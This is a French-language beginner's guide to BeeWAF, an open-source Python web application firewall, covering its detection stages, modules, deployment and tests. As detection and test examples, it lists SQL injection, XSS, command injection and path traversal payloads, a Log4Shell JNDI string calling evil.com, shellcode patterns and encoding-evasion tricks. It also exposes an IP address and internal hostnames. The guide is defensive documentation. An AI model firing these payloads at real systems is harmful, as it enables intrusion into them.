@@ -1,0 +1,854 @@
+================================================================================
+                    BEEWAF - DESCRIPTION COMPLETE DU PROJET
+                    Guide détaillé pour débutants
+================================================================================
+
+Ce document explique en détail chaque aspect du projet BeeWAF pour une personne
+qui ne connaît rien au projet. Lisez-le attentivement pour comprendre comment
+fonctionne ce pare-feu d'application web (WAF) de niveau entreprise.
+
+================================================================================
+PARTIE 1 : QU'EST-CE QU'UN WAF ?
+================================================================================
+
+Un WAF (Web Application Firewall) est un logiciel qui protège les applications
+web contre les attaques informatiques. Imaginez-le comme un gardien de sécurité
+qui vérifie chaque personne (requête HTTP) avant de la laisser entrer dans un
+bâtiment (votre application web).
+
+Sans WAF:
+  Hacker → Application Web → Données volées/corrompues
+
+Avec WAF:
+  Hacker → WAF (bloque l'attaque) → Application Web protégée
+
+BeeWAF est un WAF open-source développé en Python qui offre des fonctionnalités
+comparables aux solutions commerciales comme F5 BIG-IP ASM (qui coûte des 
+dizaines de milliers de dollars).
+
+
+================================================================================
+PARTIE 2 : ARCHITECTURE GÉNÉRALE DU PROJET
+================================================================================
+
+Le projet BeeWAF est organisé en plusieurs dossiers et fichiers:
+
+beehivepfe2-main/
+├── app/                    # Application principale
+│   └── main.py            # Point d'entrée FastAPI (le cerveau du WAF)
+├── waf/                   # Modules de sécurité (27 fichiers)
+│   ├── rules.py          # Règles de détection regex
+│   ├── ml_engine.py      # Moteur Machine Learning
+│   ├── bot_detector.py   # Détection des bots
+│   ├── ddos_protection.py # Protection DDoS
+│   └── ... (23 autres modules)
+├── k8s/                   # Configuration Kubernetes
+├── elk/                   # Configuration ELK Stack (logs)
+├── argocd/               # Configuration ArgoCD (déploiement)
+├── tests/                # Tests unitaires
+├── models/               # Modèles ML pré-entraînés
+├── data/                 # Données d'entraînement
+└── Dockerfile.k8s        # Image Docker de production
+
+
+================================================================================
+PARTIE 3 : COMMENT FONCTIONNE BEEWAF - LE PROCESSUS DE SÉCURITÉ
+================================================================================
+
+Quand une requête HTTP arrive sur BeeWAF, elle passe par 38 étapes de vérification
+avant d'être autorisée ou bloquée. Voici le processus détaillé:
+
+ÉTAPE 1: Extraction de l'adresse IP du client
+---------------------------------------------
+Le WAF doit savoir qui fait la requête. Il extrait l'adresse IP de plusieurs
+sources possibles:
+- X-Real-IP (en-tête ajouté par le proxy)
+- X-Forwarded-For (chaîne d'adresses IP)
+- Connexion directe
+
+Exemple: Si un hacker utilise un proxy, BeeWAF peut quand même trouver sa vraie IP.
+
+ÉTAPE 2: Normalisation du chemin (Path)
+---------------------------------------
+Les hackers essaient de cacher leurs attaques avec des encodages:
+- /admin devient /%61%64%6d%69%6e (encodage URL)
+- /../passwd devient /%2e%2e%2fpasswd
+
+BeeWAF décode automatiquement ces encodages pour voir le vrai chemin.
+
+ÉTAPE 3: Vérification des chemins sensibles
+-------------------------------------------
+Certains chemins ne doivent jamais être accessibles:
+- /etc/passwd (fichier de mots de passe Linux)
+- /.env (fichier de configuration avec secrets)
+- /wp-admin (administration WordPress)
+- /.git (dossier Git avec le code source)
+
+Si quelqu'un essaie d'y accéder → BLOQUÉ IMMÉDIATEMENT
+
+ÉTAPE 4: Protection DDoS
+------------------------
+DDoS = Distributed Denial of Service (attaque par déni de service)
+
+Un hacker envoie des milliers de requêtes pour faire planter le serveur.
+BeeWAF compte les requêtes par IP:
+- Si > 3000 requêtes/minute → Alerte DDoS
+- Si > 500 requêtes/minute → Rate limiting (ralentissement)
+
+ÉTAPE 5: Détection des bots
+---------------------------
+Un bot est un programme automatique (pas un humain). Certains sont légitimes
+(Googlebot pour le référencement), d'autres sont malveillants (scanners de
+vulnérabilités).
+
+BeeWAF maintient une base de données de 2000+ signatures de bots:
+- Bots légitimes: googlebot, bingbot, slackbot (autorisés)
+- Bots malveillants: sqlmap, nikto, metasploit (bloqués)
+
+ÉTAPE 6: Intelligence sur les menaces (Threat Intelligence)
+-----------------------------------------------------------
+BeeWAF vérifie si l'IP est connue comme malveillante:
+- Réseaux Tor (anonymat)
+- Proxys connus
+- Adresses IP déjà utilisées dans des attaques
+
+ÉTAPE 7: Protection de session
+------------------------------
+Vérifie que la session de l'utilisateur est valide:
+- Le cookie de session n'a pas été volé
+- L'IP n'a pas changé brusquement
+- Le User-Agent est le même
+
+ÉTAPE 8: Sécurité API
+---------------------
+Si l'application expose une API:
+- Vérification de la profondeur JSON (max 20 niveaux)
+- Détection des attaques GraphQL
+- Protection contre les injections JSON
+
+ÉTAPE 9: Patchs virtuels (Virtual Patching)
+-------------------------------------------
+BeeWAF contient des protections contre 37 vulnérabilités connues (CVE):
+- Log4Shell (CVE-2021-44228): Injection JNDI dans Log4j
+- Spring4Shell (CVE-2022-22965): RCE dans Spring Framework
+- ProxyLogon (CVE-2021-26855): SSRF dans Exchange
+
+Même si l'application n'est pas patchée, BeeWAF bloque ces attaques.
+
+ÉTAPE 10: Détection d'évasion
+-----------------------------
+Les hackers essaient de contourner le WAF avec des techniques d'encodage:
+- Double encodage URL: %253C devient %3C puis <
+- Entités HTML: &#60; devient <
+- Unicode: \u003c devient <
+- Base64: PA== devient <
+
+BeeWAF applique 18 couches de décodage pour voir le vrai contenu.
+
+ÉTAPE 11: Analyse des règles regex (10,003+ règles)
+---------------------------------------------------
+C'est le cœur de la détection. BeeWAF compare chaque requête à des milliers
+de motifs d'attaque connus:
+
+Exemples de motifs SQL Injection:
+- ' OR 1=1
+- UNION SELECT
+- ; DROP TABLE
+- ' AND '1'='1
+
+Exemples de motifs XSS:
+- <script>alert(1)</script>
+- javascript:alert(1)
+- onerror=alert(1)
+- <img src=x onerror=alert(1)>
+
+ÉTAPE 12: Détection Machine Learning
+------------------------------------
+Si les règles regex ne détectent rien, le ML prend le relais.
+
+Le modèle ML analyse 35+ caractéristiques de la requête:
+- Longueur de l'URL
+- Nombre de caractères spéciaux
+- Entropie (aléatoire) du payload
+- Présence de mots-clés suspects
+
+Le modèle donne un score de 0 à 1:
+- < 0.3: Normal
+- 0.3-0.7: Suspect
+- > 0.7: Malveillant (bloqué)
+
+ÉTAPE 13: Détection Zero-Day
+----------------------------
+Un Zero-Day est une attaque inconnue (pas encore dans les règles).
+BeeWAF utilise des heuristiques pour les détecter:
+- Entropie élevée (payload très aléatoire)
+- Shellcode (code binaire d'exploitation)
+- Payloads polyglottes (valides dans plusieurs contextes)
+
+ÉTAPE 14: Apprentissage adaptatif
+---------------------------------
+BeeWAF apprend du trafic normal:
+- Quels paramètres sont normaux pour chaque endpoint
+- Quelles valeurs sont acceptables
+- Quels types de contenu sont utilisés
+
+Si une requête dévie du comportement appris → Alerte
+
+ÉTAPE 15: Moteur de corrélation
+------------------------------
+BeeWAF ne regarde pas chaque requête isolément. Il cherche des patterns
+d'attaque sur plusieurs requêtes:
+
+Exemple de chaîne d'attaque:
+1. Requête 1: Scan de répertoires (/admin, /backup, /config)
+2. Requête 2: Tentative SQL Injection
+3. Requête 3: Tentative d'authentification avec credentials volés
+
+→ BeeWAF détecte que c'est une attaque coordonnée
+
+ÉTAPE 16: Prévention des fuites de données (DLP)
+------------------------------------------------
+Si la requête est autorisée, BeeWAF vérifie aussi la RÉPONSE:
+- Numéros de carte de crédit (Luhn validation)
+- Numéros de sécurité sociale
+- Clés API (AWS, GitHub, Stripe, etc.)
+- Mots de passe dans les logs
+- Clés privées (RSA, SSH)
+
+Si une fuite est détectée → La réponse est masquée ou bloquée
+
+ÉTAPE 17: Dissimulation de la réponse (Response Cloaking)
+---------------------------------------------------------
+BeeWAF peut modifier les réponses pour cacher des informations sensibles:
+- Supprimer l'en-tête "Server: Apache/2.4.41"
+- Masquer les messages d'erreur détaillés
+- Remplacer les stack traces par des messages génériques
+
+DÉCISION FINALE
+---------------
+Après toutes ces étapes, BeeWAF prend une décision:
+- AUTORISÉ: La requête est transmise à l'application backend
+- BLOQUÉ: Retourne une erreur 403 (Forbidden) au client
+
+
+================================================================================
+PARTIE 4 : LES MODULES DE SÉCURITÉ EN DÉTAIL
+================================================================================
+
+4.1 waf/rules.py - Le moteur de règles regex
+--------------------------------------------
+C'est le module le plus important. Il contient 10,003+ expressions régulières
+compilées pour détecter les attaques.
+
+Catégories d'attaques détectées:
+- SQL_INJECTION (70+ motifs): ' OR 1=1, UNION SELECT, etc.
+- XSS (50+ motifs): <script>, javascript:, onerror=, etc.
+- COMMAND_INJECTION (40+ motifs): ; ls, | cat, `whoami`, etc.
+- PATH_TRAVERSAL (30+ motifs): ../, ..%2f, etc.
+- SSRF (20+ motifs): http://localhost, file://, etc.
+- XXE (15+ motifs): <!ENTITY, SYSTEM "file:", etc.
+- LDAP_INJECTION (10+ motifs): *)(uid=*, etc.
+- NOSQL_INJECTION (15+ motifs): {$ne: null}, $where, etc.
+
+Comment ça marche:
+1. La requête est normalisée (décodage)
+2. Pour chaque catégorie, on teste tous les motifs
+3. Si un motif correspond → Attaque détectée
+
+4.2 waf/ml_engine.py - Le moteur Machine Learning
+-------------------------------------------------
+BeeWAF utilise 3 modèles ML ensembles pour détecter les attaques:
+
+Modèle 1: Isolation Forest (10% du score)
+- Détecte les anomalies (comportements inhabituels)
+- Non supervisé: apprend ce qui est "normal"
+
+Modèle 2: Random Forest (45% du score)
+- Classification supervisée
+- Entraîné sur des données d'attaques connues
+
+Modèle 3: Gradient Boosting (45% du score)
+- Classification supervisée
+- Plus précis mais plus lent
+
+Features extraites (35+):
+- url_length: Longueur totale de l'URL
+- special_char_count: Nombre de caractères spéciaux
+- entropy: Mesure de randomisation du payload
+- keyword_count: Nombre de mots-clés suspects
+- encoding_depth: Nombre d'encodages imbriqués
+- etc.
+
+4.3 waf/bot_detector.py - Détection des bots
+--------------------------------------------
+Analyse comportementale pour distinguer humains et bots:
+
+Signatures de bots (2000+):
+- Scanners: nikto, nessus, openvas, sqlmap
+- Frameworks: metasploit, burpsuite, zap
+- Crawlers: scrapy, wget, curl
+
+Analyse comportementale:
+- Vitesse des requêtes (les bots sont plus rapides)
+- Patterns de navigation (les bots suivent des séquences)
+- Absence de mouvements de souris (JS challenge)
+
+4.4 waf/ddos_protection.py - Protection DDoS
+-------------------------------------------
+Détecte différents types d'attaques DDoS:
+
+HTTP Flood:
+- Des milliers de requêtes GET/POST
+- Limite: 3000 requêtes/minute par IP
+
+Slowloris:
+- Ouvre beaucoup de connexions sans les fermer
+- Détecté par timeout de headers
+
+Slow POST:
+- Envoie un body très lentement
+- Détecté par taux de transfert minimum
+
+4.5 waf/dlp.py - Data Leak Prevention
+-------------------------------------
+Détecte et masque les données sensibles:
+
+Types de données détectées:
+- Cartes de crédit: 4111111111111111 (Visa), 5500000000000004 (MC)
+- SSN US: 123-45-6789
+- SSN France: 1 88 12 75 115 107 30
+- Clés API: AKIA... (AWS), ghp_... (GitHub), sk_live_... (Stripe)
+- IBAN: FR76 3000 4000 1234 5678 9012 345
+- Clés privées: -----BEGIN RSA PRIVATE KEY-----
+
+4.6 waf/evasion_detector.py - Détection d'évasion
+-------------------------------------------------
+18 couches de décodage pour voir le vrai contenu:
+
+Couche 1: URL decode (%3C → <)
+Couche 2: Double URL decode (%253C → %3C → <)
+Couche 3: Triple URL decode
+Couche 4: HTML entities (&#60; → <, < → <)
+Couche 5: Unicode normalization (Ｐ → P)
+Couche 6: UTF-8 overlong
+Couche 7: Base64 decode
+Couche 8: Hex decode (\x3c → <)
+Couche 9: Octal decode (\074 → <)
+Couche 10: JavaScript Unicode (\u003c → <)
+Couche 11: CSS escape
+Couche 12: Mixed encoding
+Couche 13: Null byte removal
+Couche 14: Whitespace normalization
+Couche 15: Comment stripping
+Couche 16: Case normalization
+Couche 17: Path canonicalization
+Couche 18: JSON/XML entity decoding
+
+4.7 waf/virtual_patching.py - Patchs virtuels
+---------------------------------------------
+Protection contre 37 CVE connus:
+
+CVE-2021-44228 (Log4Shell):
+- Détecte: ${jndi:ldap://evil.com/a}
+- Bloque: Toute tentative d'injection JNDI
+
+CVE-2022-22965 (Spring4Shell):
+- Détecte: class.module.classLoader...
+- Bloque: Tentative de RCE via Spring
+
+CVE-2021-26855 (ProxyLogon):
+- Détecte: X-BEResource: ...
+- Bloque: SSRF Exchange
+
+4.8 waf/zero_day_detector.py - Détection Zero-Day
+------------------------------------------------
+Détecte les attaques inconnues par heuristiques:
+
+Analyse d'entropie:
+- Normal: 3.5-5.0 bits/caractère
+- Encodé/Chiffré: 5.5-8.0 bits/caractère
+- Si > 6.0 → Suspect
+
+Détection de shellcode:
+- NOP sled: \x90\x90\x90\x90
+- Syscall patterns: \x31\xc0...\xcd\x80
+
+Payloads polyglottes:
+- XSS + SQL: '<script> UNION SELECT
+- SSTI + XSS: {{<script>
+
+4.9 waf/compliance_engine.py - Conformité
+----------------------------------------
+Score de conformité aux standards:
+
+OWASP Top 10 (2021):
+- A01: Broken Access Control
+- A02: Cryptographic Failures
+- A03: Injection
+- A04: Insecure Design
+- A05: Security Misconfiguration
+- A06: Vulnerable Components
+- A07: Auth Failures
+- A08: Integrity Failures
+- A09: Logging Failures
+- A10: SSRF
+
+PCI DSS 4.0:
+- 6.5.1-6.5.10: Code malveillant
+- 8.1-8.2: Authentification
+- 10.1-10.3: Logging
+
+4.10 waf/adaptive_learning.py - Apprentissage adaptatif
+------------------------------------------------------
+Apprend le comportement normal:
+
+Phase d'apprentissage:
+1. Observe le trafic pendant X requêtes
+2. Enregistre les paramètres normaux
+3. Calcule les statistiques (min, max, moyenne)
+
+Phase d'application:
+- Paramètre inconnu → Alerte
+- Valeur anormale → Alerte
+- Type différent → Alerte
+
+4.11 waf/session_protection.py - Protection de session
+-----------------------------------------------------
+Protège contre le vol de session:
+
+Détection de fixation:
+- Session ID changé après login
+
+Détection de hijacking:
+- IP changée
+- User-Agent changé
+
+Validation JWT:
+- Signature valide
+- Non expiré
+- Claims corrects
+
+4.12 waf/threat_intel.py - Intelligence sur les menaces
+------------------------------------------------------
+Base de connaissances des menaces:
+
+Outils d'attaque connus:
+- nikto: 90 (score de menace)
+- sqlmap: 95
+- metasploit: 95
+
+Campagnes d'exploitation:
+- Log4Shell patterns
+- Spring4Shell patterns
+- ProxyLogon patterns
+
+4.13 waf/correlation_engine.py - Moteur de corrélation
+-----------------------------------------------------
+Détecte les attaques multi-étapes:
+
+Kill Chain (Lockheed Martin):
+1. Reconnaissance → scanner_probe
+2. Weaponization → known-attack-tool
+3. Delivery → sqli, xss, cmdi
+4. Exploitation → rce, lfi
+5. Installation → webshell
+6. C2 → c2-callback
+7. Actions → data-exfil
+
+Chaînes d'attaque détectées:
+- sql_injection_campaign
+- xss_watering_hole
+- rce_exploitation
+- credential_stuffing
+
+4.14 waf/geo_block.py - Blocage géographique
+-------------------------------------------
+Filtre par localisation:
+
+Pays à haut risque:
+- KP (Corée du Nord)
+
+Pays à risque moyen:
+- CN, RU, IR, SY
+
+Détection Tor/VPN:
+- Liste des nœuds de sortie Tor
+- Plages IP des VPN connus
+
+
+================================================================================
+PARTIE 5 : DÉPLOIEMENT ET INFRASTRUCTURE
+================================================================================
+
+5.1 Docker et Kubernetes
+------------------------
+BeeWAF est déployé comme un conteneur Docker dans un cluster Kubernetes.
+
+Dockerfile.k8s:
+1. Part de python:3.11-slim
+2. Installe les dépendances (fastapi, numpy, scikit-learn)
+3. Copie le code
+4. Entraîne les modèles ML pendant le build
+5. Expose le port 8000
+
+Kubernetes Deployment:
+- Namespace: beewaf
+- Replicas: 1 (peut être augmenté)
+- Resources: 200m CPU, 512Mi RAM (min)
+- Health check: /health toutes les 30s
+
+5.2 Configuration du reverse proxy
+----------------------------------
+BeeWAF agit comme un reverse proxy:
+
+Flux de requête:
+Internet → HAProxy (207.180.211.157)
+        → Nginx Ingress
+        → BeeWAF (port 8000)
+        → Application backend
+
+BACKEND_MAP (variable d'environnement):
+{
+  "dev.idts.dpc.com.tn": "http://idts-front-service.idts-test.svc.cluster.local:80",
+  "idts.back.dpc.com.tn": "http://idts-back.idts-test.svc.cluster.local:80",
+  "front.kairos.dpc.com.tn": "http://kairos-front-service.kairos-test.svc.cluster.local:80"
+}
+
+5.3 Pipeline CI/CD (Jenkins)
+----------------------------
+Le pipeline Jenkins automatise le déploiement:
+
+Stage 1: Checkout
+- Récupère le code depuis GitLab
+
+Stage 2: Install Dependencies
+- Crée un environnement virtuel Python
+- Installe les dépendances
+
+Stage 3: Unit Tests
+- Exécute pytest sur les tests/
+
+Stage 4: Security Scan
+- pip-audit: Vérifie les vulnérabilités des dépendances
+- bandit: Analyse statique du code
+
+Stage 5: Build Docker Image
+- Construit l'image avec Dockerfile.k8s
+
+Stage 6: Integration Tests
+- Lance un conteneur de test
+- Teste SQLi, XSS, CMDi, Path Traversal
+
+Stage 7: Transfer to Cluster
+- Transfère l'image via SCP 3-hop:
+  Kali → Passerelle → HAProxy → Master K8s
+
+Stage 8: Deploy via ArgoCD
+- Importe l'image dans containerd
+- Redémarre le déploiement Kubernetes
+
+Stage 9: Verify Deployment
+- Vérifie les pods, services, santé
+
+5.4 ArgoCD (GitOps)
+-------------------
+ArgoCD synchronise l'état du cluster avec Git:
+
+Environnement DEV:
+- Sync automatique
+- Self-heal activé
+- Branche: develop
+
+Environnement PROD:
+- Sync manuel (approbation requise)
+- Branche: main
+
+5.5 ELK Stack (Logging)
+-----------------------
+Centralisation des logs:
+
+Filebeat:
+- Collecte les logs des conteneurs Docker
+- Filtre pour ne garder que beewaf_sklearn
+
+Logstash:
+- Parse les logs JSON
+- Enrichit avec des tags (sqli, xss, etc.)
+- Envoie vers Elasticsearch
+
+Elasticsearch:
+- Index: beewaf-logs-YYYY.MM.dd
+- Stocke les logs pour recherche
+
+Kibana:
+- Dashboards de visualisation
+- Alertes sur patterns d'attaque
+
+
+================================================================================
+PARTIE 6 : DONNÉES ET MODÈLES
+================================================================================
+
+6.1 Données d'entraînement
+--------------------------
+Le dossier data/ contient:
+
+csic_database.csv (29 MB):
+- Dataset de référence pour WAF
+- Requêtes HTTP légitimes et malveillantes
+- Utilisé pour entraîner les modèles ML
+
+train_kaggle.csv (30 MB):
+- Données supplémentaires de Kaggle
+- Plus de diversité d'attaques
+
+train_synthetic.csv (185 KB):
+- Données générées artificiellement
+- Complète les cas rares
+
+6.2 Modèles pré-entraînés
+------------------------
+Le dossier models/ contient:
+
+ml_engine.pkl (30 MB):
+- Modèle ML complet entraîné
+- 3 classifieurs ensembles
+- Prêt à l'emploi
+
+model.pkl (540 KB):
+- Modèle léger alternatif
+- Pour les environnements avec moins de ressources
+
+
+================================================================================
+PARTIE 7 : TESTS ET VALIDATION
+================================================================================
+
+7.1 Tests unitaires
+-------------------
+tests/run_tests.py:
+- Test /health (doit retourner {"status": "ok"})
+- Test /echo avec payload bénin
+- Test /echo avec SQLi (doit être bloqué)
+- Test /echo avec XSS (doit être bloqué)
+
+tests/test_admin_rules.py:
+- Test l'endpoint /admin/rules
+- Vérifie que les règles sont listées
+
+tests/test_rate_limit.py:
+- Envoie 65 requêtes en boucle
+- Vérifie que le rate limiting fonctionne
+
+7.2 Tests d'intégration (dans Jenkins)
+--------------------------------------
+Exécutés dans un conteneur Docker:
+
+Test SQL Injection:
+curl -X POST http://beewaf/echo -d "' OR 1=1--"
+→ Attendu: {"blocked": true, "reason": "regex-sqli"}
+
+Test XSS:
+curl -X POST http://beewaf/echo -d "<script>alert(1)</script>"
+→ Attendu: {"blocked": true, "reason": "regex-xss"}
+
+Test Command Injection:
+curl -X POST http://beewaf/echo -d "; cat /etc/passwd"
+→ Attendu: {"blocked": true, "reason": "regex-cmdi"}
+
+Test Path Traversal:
+curl "http://beewaf/echo?file=../../etc/passwd"
+→ Attendu: {"blocked": true, "reason": "regex-path-traversal"}
+
+
+================================================================================
+PARTIE 8 : CONFIGURATION ET VARIABLES D'ENVIRONNEMENT
+================================================================================
+
+Variables obligatoires:
+----------------------
+BACKEND_URL=http://backend:80
+  → URL de l'application à protéger
+
+BACKEND_MAP={"host1":"url1","host2":"url2"}
+  → Routage multi-backend par Host header
+
+Variables optionnelles:
+----------------------
+BEEWAF_API_KEY=secret-key
+  → Clé API pour l'admin
+
+BEEWAF_RATE_LIMIT_MAX=500
+  → Max requêtes par fenêtre
+
+BEEWAF_RATE_LIMIT_WINDOW=60
+  → Fenêtre en secondes
+
+BEEWAF_DDOS_RPM_LIMIT=3000
+  → Seuil DDoS (requêtes/minute)
+
+BEEWAF_DDOS_THROTTLE_MODE=delay
+  → Mode: "delay" ou "block"
+
+ML_MODE=advanced
+  → Mode ML: "basic" ou "advanced"
+
+BEEWAF_MODEL_PATH=/app/models/ml_engine.pkl
+  → Chemin du modèle ML
+
+
+================================================================================
+PARTIE 9 : API ET ENDPOINTS
+================================================================================
+
+Endpoints de santé:
+------------------
+GET /health
+  → {"status": "ok", "version": "7.2"}
+
+GET /metrics
+  → Métriques Prometheus
+
+Endpoints d'administration:
+--------------------------
+GET /admin/rules
+  → Liste toutes les règles regex
+
+GET /admin/stats
+  → Statistiques de blocage
+
+GET /admin/blocked-ips
+  → Liste des IP bloquées
+
+DELETE /admin/blocked-ips/{ip}
+  → Débloquer une IP
+
+Endpoints de test:
+-----------------
+POST /echo
+  → Echo le body de la requête (pour tests)
+
+ANY /{path}
+  → Proxy vers le backend
+
+
+================================================================================
+PARTIE 10 : CONFORMITÉ ET STANDARDS
+================================================================================
+
+OWASP Top 10 (2021):
+-------------------
+A01 - Broken Access Control:
+  → Détecté par: path-traversal, auth_bypass, session-violation
+
+A02 - Cryptographic Failures:
+  → Détecté par: dlp-leak, weak-session-id
+
+A03 - Injection:
+  → Détecté par: sqli, xss, cmdi, ldap, nosql
+
+A04 - Insecure Design:
+  → Détecté par: rate-limit, brute
+
+A05 - Security Misconfiguration:
+  → Détecté par: sensitive-path, stack-trace
+
+A06 - Vulnerable Components:
+  → Détecté par: virtual-patch, cve
+
+A07 - Auth Failures:
+  → Détecté par: brute, jwt-bypass, credential-stuffing
+
+A08 - Integrity Failures:
+  → Détecté par: deserialization, cookie-tampering
+
+A09 - Logging Failures:
+  → Détecté par: log_injection
+
+A10 - SSRF:
+  → Détecté par: ssrf, c2-callback
+
+PCI DSS 4.0:
+-----------
+6.5.1 - Injection flaws: ✓ Protégé
+6.5.2 - Buffer overflow: ✓ Détecté
+6.5.3 - Insecure crypto: ✓ DLP
+6.5.4 - Sensitive data: ✓ DLP
+6.5.6 - Security misconfig: ✓ Rules
+6.5.7 - XSS: ✓ Protégé
+6.5.8 - Improper access: ✓ Session
+6.5.9 - CSRF: ✓ Token validation
+6.5.10 - Broken auth: ✓ Session
+
+
+================================================================================
+PARTIE 11 : STATISTIQUES DU PROJET
+================================================================================
+
+Code:
+-----
+- Fichiers Python: 40+
+- Lignes de code: ~50,000+
+- Modules de sécurité: 27
+
+Détection:
+----------
+- Règles regex: 10,003+
+- Signatures de bots: 2,000+
+- CVE patchés: 37
+- Couches de décodage: 18
+- Features ML: 35+
+
+Infrastructure:
+--------------
+- Fichiers Kubernetes: 15+
+- Stages Jenkins: 9
+- Environnements: 2 (dev, prod)
+
+
+================================================================================
+PARTIE 12 : COMMENT UTILISER CE PROJET
+================================================================================
+
+Pour démarrer en local:
+----------------------
+1. Installer Python 3.11+
+2. pip install -r requirements.txt
+3. python train_ml_models.py
+4. uvicorn app.main:app --host 0.0.0.0 --port 8000
+
+Pour déployer en production:
+---------------------------
+1. Construire l'image: docker build -f Dockerfile.k8s -t beewaf:latest .
+2. Pousser vers le cluster (via SCP + ctr import)
+3. Appliquer les manifests Kubernetes
+4. Configurer ArgoCD pour le GitOps
+
+Pour tester:
+-----------
+curl -X POST http://localhost:8000/echo -d "' OR 1=1--"
+# Attendu: {"blocked": true, "reason": "regex-sqli"}
+
+
+================================================================================
+CONCLUSION
+================================================================================
+
+BeeWAF est un WAF complet de niveau entreprise qui offre:
+
+✓ Détection multi-couches (regex + ML + heuristiques)
+✓ Protection contre 62 types d'attaques
+✓ 10,003+ règles de détection
+✓ Apprentissage adaptatif
+✓ Protection Zero-Day
+✓ Conformité OWASP/PCI DSS
+✓ Déploiement Kubernetes automatisé
+✓ Pipeline CI/CD complet
+✓ Monitoring avec ELK Stack
+
+Ce projet est conçu pour protéger des applications web en production contre
+les menaces modernes, tout en étant facile à déployer et à maintenir.
+
+================================================================================
+FIN DU DOCUMENT
+================================================================================
